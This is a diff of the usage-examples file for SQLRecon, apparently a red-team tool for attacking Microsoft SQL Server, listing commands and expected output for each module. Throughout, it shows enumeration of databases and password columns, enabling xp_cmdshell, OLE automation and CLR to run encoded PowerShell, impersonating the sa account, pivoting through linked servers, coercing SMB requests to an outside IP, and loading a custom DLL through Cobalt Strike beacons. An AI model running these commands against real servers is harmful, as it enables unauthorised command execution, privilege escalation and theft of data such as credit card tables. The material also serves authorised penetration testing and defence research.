@@ -1,17 +1,23 @@
 # Examples
 
 ## Authenticating using Windows credentials
-`SQLRecon.exe -a windows -s sql01 -d master -m whoami`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m whoami`
 
 Expected output:
 ```
-[+] Logged in as: 
+[+] Logged in as:
+LAB\jsmith
 
-LAB\skawa
+[+] Mapped to the user:
+guest
+
+[+] Roles:
+User is a member of public role
+User is NOT a member of sysadmin role
 ```
 
 ## Authenticating using Local credentials
-`SQLRecon.exe -a local -s sql01 -d master -u sa -p Password123 -m whoami`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m whoami`
 
 Expected output:
 ```
@@ -30,88 +36,99 @@ Expected output:
 skawa@domain.com
 ```
 
-
 ## Using Standard Modules
 
 **query**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m query -o "SELECT @@SERVERNAME;"`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m query -o "select @@version;"`
 
 Expected output:
 ```
-[+] Executing: SELECT @@SERVERNAME;
+[+] Executing: select @@version; on sql01:
 
-SQL01
+column0 |
+----------
+Microsoft SQL Server 2019 (RTM) - 15.0.2000.5 (X64)
+        Sep 24 2019 13:48:23
+        Copyright (C) 2019 Microsoft Corporation
+        Express Edition (64-bit) on Windows Server 2019 Standard 10.0 <X64> (Build 17763: ) (Hypervisor)
+ |
 ```
-
-
 
 **whoami**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m whoami`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m whoami`
 
 Expected output:
 ```
-[+] Logged in as: 
+[+] Logged in as:
+LAB\jsmith
 
-LAB\skawa
-```
-
-**mapped**
-
-`SQLRecon.exe -a windows -s sql01 -d master -m mapped`
-
-Expected output:
-```
-[+] Mapped to the user: 
-
+[+] Mapped to the user:
 guest
-```
 
-**roles**
-
-`SQLRecon.exe -a windows -s sql01 -d master -m roles`
-
-Expected output:
-```
-[+] Enumerating roles: 
-
-[+] User is a member of public role
-[!] User is NOT a member of sysadmin role
+[+] Roles:
+User is a member of public role
+User is NOT a member of sysadmin role
 ```
 
 **databases**
 
-`SQLRecon.exe -a windows -s sql02 -d master -m databases`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m databases`
 
 Expected output:
 ```
-[+] Databases: 
+[+] Databases in sql01:
 
-master
-tempdb
-model
-msdb
-credit-cards
+dbid | name | crdate | filename |
+----------------------------------
+1 | master | 4/8/2003 9:13:36 AM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\master.mdf |
+2 | tempdb | 3/23/2022 1:36:01 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\tempdb.mdf |
+3 | model | 4/8/2003 9:13:36 AM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\model.mdf |
+4 | msdb | 9/24/2019 2:21:42 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\MSDBData.mdf |
+5 | AdventureWorksLT2019 | 3/17/2022 1:45:04 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\AdventureWorksLT2012.mdf |
+```
+
+**tables**
+
+Ensure that you set the `-o` parameter to the database you want retrieve tables from.
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m tables -o AdventureWorksLT2019`
+
+Expected output:
+```
+[+] Tables in AdventureWorksLT2019:
+
+TABLE_CATALOG | TABLE_SCHEMA | TABLE_NAME | TABLE_TYPE |
+---------------------------------------------------------
+AdventureWorksLT2019 | dbo | ErrorLog | BASE TABLE |
+AdventureWorksLT2019 | dbo | BuildVersion | BASE TABLE |
+AdventureWorksLT2019 | SalesLT | Address | BASE TABLE |
+AdventureWorksLT2019 | SalesLT | Customer | BASE TABLE |
+AdventureWorksLT2019 | SalesLT | CustomerAddress | BASE TABLE |
+AdventureWorksLT2019 | SalesLT | Product | BASE TABLE |
+<snipped>
 ```
 
 **search**
 
 Ensure that you set the database parameter (-d) to the database you want to search.
 
-`SQLRecon.exe -a windows -s sql01 -d cc -m search -o pass`
+`SQLRecon.exe -a Windows -s SQL01 -d AdventureWorksLT2019 -m search -o password`
 
 Expected output:
 ```
-[+] Searching for columns containing pass in cc
+[+] Searching for columns containing password in adventureworkslt2019:
 
-Table name: users
-Column name: passwords
+table_name | column_name |
+---------------------------
+Customer | PasswordHash |
+Customer | PasswordSalt |
 ```
 
 **smb**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m smb -o \\192.168.40.12\tmp`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m smb -o \\192.168.40.12\tmp`
 
 Expected output:
 ```
@@ -120,255 +137,386 @@ Expected output:
 
 **enablexp**
 
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m enablexp`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enablexp`
 
 Expected output:
 ```
-[+] Enabling xp_cmdshell on: sql02
+[+] Enabling xp_cmdshell on: sql02:
 
-[+] Successfully enabled xp_cmdshell.
-```
-
-**xpcmd**
-
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m xpcmd -o whoami`
-
-Expected output:
-```
-[+] Executing whoami on sql02
-
-nt service\mssqlserver
+SUCCESS: Enabled xp_cmdshell
 ```
 
 **disablexp**
 
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m disablexp`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disablexp`
 
 Expected output:
 ```
-[+] Disabling xp_cmdshell on: sql02
+[+] Disabling xp_cmdshell on: sql02:
 
-[+] Successfully disabled xp_cmdshell.
+SUCCESS: Disabled xp_cmdshell
 ```
+
+**xpcmd**
+
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m xpcmd -o tasklist`
+
+Expected output:
+```
+
+[+] Executing 'tasklist' on sql02:
+
+
+output |
+---------
+ |
+Image Name                     PID Session Name        Session#    Mem Usage |
+========================= ======== ================ =========== ============ |
+System Idle Process              0 Services                   0          8 K |
+System                           4 Services                   0        152 K |
+Registry                       104 Services                   0    109,152 K |
+smss.exe                       288 Services                   0      1,252 K |
+csrss.exe                      404 Services                   0      5,464 K |
+wininit.exe                    508 Services                   0      7,056 K |
+<snipped>
+```
+
 
 **enableole**
 
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m enableole`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enableole`
 
 Expected output:
 ```
 [+] Enabling Ole Automation Procedures on: sql02
 
-[+] Successfully enabled OLE Automation Procedures.
-```
-
-**olecmd**
-
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m olecmd -o "powershell -exec bypass -nop echo 1 > c:\temp\ole.txt"`
-
-Expected output:
-```
-[+] Executing powershell echo 1 > c:\temp\ole.txt as sa on sql02
-
-[+] Successfully executed command.
+SUCCESS: Enabled Ole Automation Procedures
 ```
 
 **disableole**
 
-`SQLRecon.exe -a local -s sql02 -d master -u sa -p Password123 -m disableole`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disableole`
 
 Expected output:
 ```
 [+] Disabling Ole Automation Procedures on: sql02
 
-[+] Successfully disabled OLE Automation Procedures.
+SUCCESS: Disabled Ole Automation Procedures
+```
+
+**olecmd**
+
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m olecmd -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' on sql02
+
+[+] Setting sp_oacreate to: IHzvUkXg
+
+[+] Setting sp_oamethod to: MiXvobpH
+
+[+] Successfully executed command. Destroyed sp_oamethod.
 ```
 
 **enableclr**
 
-`SQLRecon.exe -a local -s sql01 -d master -u sa -p Password123 -m enableclr`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m enableclr`
 
 Expected output:
 ```
-[+] Enabling CLR integration on: sql01
+[+] Enabling CLR integration on: sql02
 
-[+] Successfully enabled CLR integration.
+SUCCESS: Enabled CLR
 ```
 
 **disableclr**
 
-`SQLRecon.exe -a local -s sql01 -d master -u sa -p Password123 -m disablecl`
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m disableclr`
 
 Expected output:
 ```
-[+] Disabling CLR integration on: sql01
+[+] Disabling CLR integration on: sql02
 
-[+] Successfully disabled CLR integration.
+SUCCESS: Disabled CLR
+```
+
+**clr**
+
+Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
+- Upload hollow.dll to the system you have a beacon on
+- Then use inline-ExecuteAssembly or execute-assembly to specify the location of the DLL on disk
+- You can then delete the DLL after the command has run
+
+Please refer to [sql.cs](https://gist.github.com/skahwah/c92a8ce41f529f40c14715c91b8f90ce) or [hollow.cs](https://gist.github.com/skahwah/a585e176e4a5cf319b0c759637f5c410) to see how to build a custom DLL that is compatible with SQL CLR attacks.
+
+`SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m clr -o c:\temp\hollow.dll -f BaconTime`
+
+Expected output:
+```
+[+] Performing CLR custom assembly attack on: sql02
+
+[+] c:\temp\hollow.dll is 6656 bytes, this will take a minute ...
+
+[+] SUCCESS: Added SHA-512 hash for c:\temp\hollow.dll to sp_add_trusted_assembly.
+
+[+] Loading DLL into stored procedure 'BaconTime'
+
+[+] SUCCESS: Added [ytgBQyLK].[StoredProcedures].[BaconTime]
+
+[+] Executing DLL ...
+
+[+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
 **impersonate**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m impersonate`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m impersonate`
 
 Expected output:
 ```
-[+] Enumerating accounts that can be impersonated: 
+[+] Enumerating accounts that can be impersonated on sql02:
 
-sa
+
+name |
+-------
+sa |
 ```
 
 **links**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m links`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m links`
 
 Expected output:
 ```
-[+] Additional Links: 
+[+] Additional Links on sql01:
 
-SQL01
-SQL02
-SQL03
+name | provider | data_source |
+--------------------------------
+SQL02 | SQLNCLI | SQL02 |
 ```
 
 ## Using Impersonation Modules
 
-**iquery**
+**iwhoami**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m iquery -i sa -o "SELECT SYSTEM_USER;"`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m iwhoami -i sa`
 
 Expected output:
 ```
-[+] Executing SELECT SYSTEM_USER; as sa on sql01
-
+[+] Logged in as:
 sa
+
+[+] Mapped to the user:
+dbo
+
+[+] Roles:
+User is a member of public role
+User is a member of sysadmin role
+```
+
+**iquery**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m iquery -i sa -o "select system_user;"`
+
+Expected output:
+```
+[+] Executing select system_user; as sa on sql02:
+
+column0 |
+----------
+sa |
 ```
 
 **ienablexp**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m ienablexp -i sa`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m ienablexp -i sa`
 
 Expected output:
 ```
-[+] Enabling xp_cmdshell as sa on sql01
+[+] Enabling xp_cmdshell as sa on sql02
 
-[+] Successfully enabled xp_cmdshell.
-```
-
-**ixpcmd**
-
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m ixpcmd -i sa -o date`
-
-Expected output:
-```
-[+] Executing date as sa on sql01
-
-The current date is: Wed 05/26/2021 
+SUCCESS: Enabled xp_cmdshell
 ```
 
 **idisablexp**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m idisablexp -i sa`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m idisablexp -i sa`
 
 Expected output:
 ```
-[+] Disabling xp_cmdshell as sa on sql01
+[+] Disabling xp_cmdshell as sa on sql02
 
-[+] Successfully disabled xp_cmdshell.
+SUCCESS: Disabled xp_cmdshell
+```
+
+**ixpcmd**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m ixpcmd -i sa -o "powershell -nop -noexit ps"`
+
+Expected output:
+```
+[+] Executing 'powershell -nop -noexit ps' as sa on sql02
+
+output |
+---------
+ |
+Handles  NPM(K)    PM(K)      WS(K)     CPU(s)     Id  SI ProcessName
+-------  ------    -----      -----     ------     --  -- -----------
+     74       5     4324       3824       0.02   1116   0 cmd        
+    133       9     6572      11112       0.00   5884   0 conhost    
+    438      14     2464       5468       0.44    404   0 csrss      
+    167      13     1668       4792       0.06    516   1 csrss      
+    324      14     2820      11012       1.91   2356   2 csrss      
 ```
 
 **ienableole**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m ienableole -i sa`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m ienableole -i sa`
 
 Expected output:
 ```
-[+] Enabling Ole Automation Procedures as sa on sql01
+[+] Enabling Ole Automation Procedures as sa on sql02
 
-[+] Successfully enabled OLE Automation Procedures.
-```
-
-**iolecmd**
-
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m iolecmd -i sa -o "powershell -exec bypass -nop echo 1 > c:\temp\ole.txt"`
-
-Expected output:
-```
-[+] Executing powershell echo 1 > c:\temp\ole.txt as sa on sql01
-
-[+] Successfully executed command.
+SUCCESS: Enabled Ole Automation Procedures
 ```
 
 **idisableole**
 
-`SQLRecon.exe -a local -s sql01 -d master -u map -p Password123 -m idisableole -i sa`
+`SQLRecon.exe -a Windows -s SQL02 -d master -m idisableole -i sa`
 
 Expected output:
 ```
-[+] Disabling Ole Automation Procedures as sa on sql01
+[+] Disabling Ole Automation Procedures as sa on sql02
 
-[+] Successfully disabled OLE Automation Procedures.
+SUCCESS: Disabled Ole Automation Procedures
+```
+
+**iolecmd**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m iolecmd -i sa -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' as sa on sql02
+
+[+] Setting sp_oacreate to: JqPFVyiy
+
+[+] Setting sp_oamethod to: uuPDWlYp
+
+[+] Successfully executed command. Destroyed sp_oamethod.
+```
+
+**ienableclr**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m ienableclr -i sa`
+
+Expected output:
+```
+[+] Enabling CLR Integration as sa on sql02
+
+SUCCESS: Enabled CLR
+```
+
+**idisableclr**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m idisableclr -i sa`
+
+Expected output:
+```
+[+] Disabling CLR Integration as sa on sql02
+
+SUCCESS: Disabled CLR
+```
+
+**iclr**
+
+Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
+- Upload hollow.dll to the system you have a beacon on
+- Then use inline-ExecuteAssembly or execute-assembly to specify the location of the DLL on disk
+- You can then delete the DLL after the command has run
+
+Please refer to [sql.cs](https://gist.github.com/skahwah/c92a8ce41f529f40c14715c91b8f90ce) or [hollow.cs](https://gist.github.com/skahwah/a585e176e4a5cf319b0c759637f5c410) to see how to build a custom DLL that is compatible with SQL CLR attacks.
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m iclr -i sa -o c:\temp\hollow.dll -f BaconTime`
+
+Expected output:
+```
+[+] Performing CLR custom assembly attack as sa on sql02
+
+[+] c:\temp\hollow.dll is 6656 bytes, this will take a minute ...
+
+[!] Hash already exists in sp_add_trusted_assembly. Deleting it before moving forward.
+
+[+] SUCCESS: Added SHA-512 hash for c:\temp\hollow.dll to sp_add_trusted_assembly.
+
+[+] Loading DLL into stored procedure 'BaconTime'
+
+[+] SUCCESS: Added [iKlqQBCe].[StoredProcedures].[BaconTime]
+
+[+] Executing DLL ...
+
+[+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
 ## Using Linked SQL Server Modules
+
 **lquery**
 
-`SQLRecon.exe -a local -s sql01 -d master -u sa -p Password123 -m lquery -l SQL02 -o "SELECT @@SERVERNAME;"`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lquery -l SQL02 -o "SELECT @@SERVERNAME;"`
 
 Expected output:
 ```
-[+] Executing SELECT @@SERVERNAME; on SQL02 via sql01
+[+] Executing SELECT @@SERVERNAME; on SQL02 via sql01:
 
-SQL02
+column0 |
+----------
+SQL02\SQLEXPRESS |
 ```
 
 **lwhoami**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m lwhoami -l SQL02`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lwhoami -l SQL02`
 
 Expected output:
 ```
-[+] Executing 'SELECT SYSTEM_USER' on SQL02 via sql01
+[+] Determining user permissions on SQL02 via sql01:
 
 [+] Logged in as:
-
 sa
-```
-**lroles**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m lroles -l SQL02`
+[+] Mapped to the user:
+dbo
 
-Expected output:
-```
-[+] Enumerating roles on SQL02 via sql01
-
-[+] User is a member of public role
-[+] User is a member of sysadmin role
+[+] Roles:
+User is a member of public role
+User is a member of sysadmin role
 ```
 
 **ldatabases**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m ldatabases -l SQL02`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m ldatabases -l SQL02`
 
 Expected output:
 ```
-[+] Databases on SQL02 via sql01
+[+] Databases on SQL02 via sql01:
 
-name |
--------
-master |
-tempdb |
-model |
-msdb |
-SuperSecretDB |
+dbid | name | crdate | filename |
+----------------------------------
+1 | master | 4/8/2003 9:13:36 AM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\master.mdf |
+2 | tempdb | 3/23/2022 1:27:40 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\tempdb.mdf |
+3 | model | 4/8/2003 9:13:36 AM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\model.mdf |
+4 | msdb | 9/24/2019 2:21:42 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\MSDBData.mdf |
+5 | SuperSecretDB | 3/17/2022 4:17:27 PM | C:\Program Files\Microsoft SQL Server\MSSQL15.SQLEXPRESS\MSSQL\DATA\SuperSecretDB.mdf |
 ```
 
 **ltables**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m ltables -o SuperSecretDB -l SQL02`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m ltables -l SQL02 -o SuperSecretDB`
 
 Expected output:
 ```
-[+] Tables in database master on SQL02 via sql01
+[+] Tables in database SuperSecretDB on SQL02 via sql01:
 
 TABLE_CATALOG | TABLE_SCHEMA | TABLE_NAME | TABLE_TYPE |
 ---------------------------------------------------------
@@ -377,9 +525,123 @@ SuperSecretDB | dbo | CreditCards | BASE TABLE |
 
 **lsmb**
 
-`SQLRecon.exe -a windows -s sql01 -d master -m lsmb -o \\192.168.0.48\test -l SQL02`
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lsmb -o \\192.168.0.48\test -l SQL02`
 
 Expected output:
 ```
 [+] Sending SMB Request from SQL02 to \\192.168.0.48\test via sql01
+```
+
+**lenablerpc**
+
+`SQLRecon.exe -a Local -u sa -p Password123 -s SQL01 -d master -m lenablerpc -l SQL02`
+
+Expected output:
+```
+[+] Enabling RPC on: SQL02
+
+SUCCESS: Enabled RPC
+```
+
+**ldisablerpc**
+
+`SQLRecon.exe -a Local -u sa -p Password123 -s SQL01 -d master -m ldisablerpc -l SQL02`
+
+Expected output:
+```
+[+] Disabling RPC on: SQL02
+
+SUCCESS: Disabled RPC
+```
+
+**lenablexp**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lenablexp -l SQL02`
+
+Expected output:
+```
+[+] Enabling xp_cmdshell on SQL02 via sql01:
+
+SUCCESS: Enabled xp_cmdshell
+```
+
+**ldisablexp**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m ldisablexp -l SQL02`
+
+Expected output:
+```
+[+] Disabling xp_cmdshell on SQL02 via sql01:
+
+SUCCESS: Disabled xp_cmdshell
+```
+
+**lxpcmd**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lxpcmd -l SQL02 -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' on SQL02 via sql01:
+
+SUCCESS: Command Executed
+```
+
+**lenableole**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lenableole -l SQL02`
+
+Expected output:
+```
+[+] Enabling OLE Automation Procedures on SQL02 via sql01:
+
+SUCCESS: Enabled OLE Automation Procedures
+```
+
+**ldisableole**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m ldisableole -l SQL02`
+
+Expected output:
+```
+[+] Disabling OLE Automation Procedures on SQL02 via sql01:
+
+SUCCESS: Disabled OLE Automation Procedures
+```
+
+**lolecmd**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lolecmd -l SQL02 -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' on SQL02 via sql01:
+
+[+] Setting sp_oacreate to: GpWrjpkz
+
+[+] Setting sp_oamethod to: rCgcRVJg
+
+[+] Successfully executed command. Destroyed sp_oamethod.
+```
+
+**lenableclr**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m lenableclr -l SQL02`
+
+Expected output:
+```
+[+] Enabling CLR integration on SQL02 via sql01:
+
+SUCCESS: Enabled CLR
+```
+
+**ldisableclr**
+
+`SQLRecon.exe -a Windows -s SQL01 -d master -m ldisableclr -l SQL02`
+
+Expected output:
+```
+[+] Disabling CLR integration on SQL02 via sql01:
+
+SUCCESS: Disabled CLR
 ```
